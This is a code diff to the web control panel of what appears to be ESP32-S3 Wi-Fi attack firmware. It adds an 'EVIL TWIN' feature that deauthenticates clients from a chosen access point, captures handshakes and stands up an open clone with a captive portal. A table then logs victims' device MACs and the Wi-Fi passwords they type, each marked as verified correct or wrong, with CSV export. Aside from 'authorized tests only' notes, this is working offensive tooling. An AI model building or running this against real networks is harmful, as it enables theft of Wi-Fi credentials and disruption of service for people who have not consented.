@@ -66,6 +66,7 @@ const char INDEX_HTML[] PROGMEM = R"HTMLPAGE(
 <nav id="nav">
   <button data-t="recon" class="on">RECON</button>
   <button data-t="attack">ATTACK</button>
+  <button data-t="twin">EVIL TWIN</button>
   <button data-t="portal">PORTAL</button>
   <button data-t="ble">BLE</button>
   <button data-t="logs">LOGS</button>
@@ -130,6 +131,36 @@ pwned_01</textarea>
     </div>
   </div>
 
+  <!-- EVIL TWIN -->
+  <div class="tab" id="t-twin">
+    <div class="card">
+      <h3>EVIL TWIN — one button</h3>
+      <div class="warn" style="margin:0 0 8px">Deauth + handshake capture + same-SSID clone +
+        captive portal, in one flow. The control AP is replaced by the open clone — reconnect to
+        the clone SSID and manage at <b>http://192.168.4.1/panel</b>. Authorized tests only.</div>
+      <label>Target (from last Wi-Fi scan)</label>
+      <select id="twPick"><option value="">— pick an AP —</option></select>
+      <label>SSID to clone</label><input id="twSsid" placeholder="Target SSID">
+      <div class="row">
+        <div><label>BSSID</label><input id="twB" placeholder="AA:BB:CC:DD:EE:FF"></div>
+        <div><label>Channel</label><input id="twC" type="number" value="1"></div>
+      </div>
+      <div class="row"><button class="act" id="twStart">START EVIL TWIN</button>
+      <button class="act stop" id="twStop">STOP</button></div>
+      <div class="status" id="twSt"></div>
+      <div class="grid" id="twStats" style="margin-top:8px"></div>
+    </div>
+    <div class="card">
+      <h3>PROOF / EVIDENCE</h3>
+      <div class="row"><button class="act sec" id="twRef">REFRESH</button>
+      <button class="act sec" id="twCsv">EXPORT CSV</button>
+      <button class="act stop" id="twClr">CLEAR</button></div>
+      <div class="status" id="twEvSt"></div>
+      <table><thead><tr><th>Time</th><th>Device MAC</th><th>Password</th><th>Proof</th></tr></thead>
+      <tbody id="twRows"></tbody></table>
+    </div>
+  </div>
+
   <!-- PORTAL -->
   <div class="tab" id="t-portal">
     <div class="card">
@@ -180,7 +211,7 @@ pwned_01</textarea>
     </div>
   </div>
 
-  <footer>ESP32-S3 Recon Panel · v0.5 · authorized / lab use only</footer>
+  <footer>ESP32-S3 Recon Panel · v0.6 · authorized / lab use only</footer>
 </div>
 
 <script>
@@ -224,8 +255,9 @@ async function scan(){if(scanning)return;scanning=true;
 function renderScan(){const n=[...lastScan].sort((a,b)=>b.rssi-a.rssi);
   $('#scRows').innerHTML=n.map(x=>`<tr><td>${x.ssid}<div class="mac">${x.bssid}</div></td>
     <td>${x.ch}</td><td>${x.enc}</td><td class="${sig(x.rssi)}">${x.rssi}</td></tr>`).join('');
-  $('#dPick').innerHTML='<option value="">— pick an AP —</option>'+
+  const opts='<option value="">— pick an AP —</option>'+
     n.map((x,i)=>`<option value="${i}">${x.ssid} (ch${x.ch})</option>`).join('');
+  $('#dPick').innerHTML=opts; $('#twPick').innerHTML=opts;
   window._pn=n;}
 $('#scan').onclick=scan;
 $('#auto').onclick=e=>{if(autoT){clearInterval(autoT);autoT=null;e.target.textContent='AUTO: OFF';}
@@ -253,6 +285,26 @@ async function sfStatus(){if(!$('#t-attack').classList.contains('on'))return;
     (d.probeSsids||[]).map(s=>`<span class="pill">${s}</span>`).join('')+
     '<div class="k" style="color:var(--muted);font-size:10px;margin-top:6px">CLIENTS</div>'+
     (d.clients||[]).map(s=>`<span class="pill mac">${s}</span>`).join('');}catch(e){}}
+
+// ---- evil twin ----
+$('#twPick').onchange=e=>{const x=window._pn&&window._pn[e.target.value];
+  if(x){$('#twB').value=x.bssid;$('#twC').value=x.ch;$('#twSsid').value=x.ssid;}};
+$('#twStart').onclick=async()=>{const r=await j('/api/eviltwin/start?'+qs({bssid:$('#twB').value,ssid:$('#twSsid').value,ch:$('#twC').value}));
+  $('#twSt').innerHTML=r.ok?'<span class="on-txt">● started — capturing handshake &amp; deauthing; reconnect to the clone SSID</span>':'error: bad BSSID / SSID / channel';};
+$('#twStop').onclick=async()=>{await j('/api/eviltwin/stop');$('#twSt').textContent='stopped';};
+$('#twRef').onclick=twEvidence;
+$('#twCsv').onclick=()=>{location.href='/api/eviltwin/evidence.csv';};
+$('#twClr').onclick=async()=>{if(confirm('Clear evidence?')){await j('/api/eviltwin/evidence/clear');twEvidence();}};
+async function twPoll(){if(!$('#t-twin').classList.contains('on'))return;
+  try{const d=await j('/api/eviltwin/status');
+  $('#twStats').innerHTML=[['Phase',d.phase],['Handshake',d.handshake?'✓':'—'],['Victims',d.victims],['Channel',d.ch]]
+    .map(([k,v])=>`<div class="stat"><div class="k">${k}</div><div class="v">${v}</div></div>`).join('');}catch(e){}
+  twEvidence();}
+async function twEvidence(){try{const d=await j('/api/eviltwin/evidence');
+  $('#twEvSt').textContent=(d.handshake?'handshake ✓ · ':'no handshake · ')+d.count+' attempts';
+  const pr=r=>r==='correct'?'<span class="s-hi">✓ CORRECT</span>':r==='wrong'?'<span class="s-lo">✗ wrong</span>':'<span class="s-mid">? unverified</span>';
+  $('#twRows').innerHTML=(d.rows||[]).slice().reverse().map(x=>
+    `<tr><td>${(x.t/1000|0)}s</td><td class="mac">${x.mac}</td><td>${x.pass}</td><td>${pr(x.result)}</td></tr>`).join('');}catch(e){}}
 
 // ---- portal ----
 $('#pStart').onclick=async()=>{const r=await j('/api/portal/start?'+qs({ssid:$('#pSsid').value,tmpl:$('#pTmpl').value}));
@@ -283,7 +335,7 @@ $('#lgClr').onclick=async()=>{if(confirm('Clear captured credentials?')){await j
 
 // pollers
 info();setInterval(info,4000);
-setInterval(()=>{atkStatus();sfStatus();bleStatus();},2000);
+setInterval(()=>{atkStatus();sfStatus();bleStatus();twPoll();},2000);
 </script>
 </body>
 </html>
